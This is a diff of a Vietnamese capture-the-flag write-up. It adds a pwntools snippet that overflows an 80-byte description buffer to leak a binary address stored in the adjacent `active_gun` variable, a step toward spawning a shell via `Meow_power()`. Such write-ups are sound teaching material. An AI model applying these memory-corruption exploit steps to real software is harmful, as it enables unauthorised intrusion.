@@ -502,9 +502,23 @@ description chỉ chứa tối đa 80 bytes nhưng hàm read cho nhập 88 bytes
 
 Mục tiêu của ta sẽ là gọi `Meow_power()` để tạo shell nên cần leak binary.
 
-<img width="682" height="300" alt="image" src="https://github.com/user-attachments/assets/09f94786-9aa3-474b-ba49-6fba523ddf32" />
+<img width="682" height="320" alt="image" src="https://github.com/user-attachments/assets/67848073-fe93-4221-9397-94797c527ad4" />
 
+Biến `active_gun` nằm ngay dưới `inventory` và chứa một địa chỉ binary.
 
+Nối chuỗi 80 byte từ description xuống vừa chạm tới `active_gun` để leak địa chỉ.
+
+```py
+p.sendlineafter(b'>',b'1')  #buy
+p.sendlineafter(b'>',b'0')
+p.sendlineafter(b'>',b'9')
+
+p.sendlineafter(b'>',b'5')  #choose_gun
+p.sendlineafter(b'>',b'9')
+
+p.sendlineafter(b'>',b'4')  #change_disc
+p.sendafter(b'>',b'A'*80)
+```
 
 
 
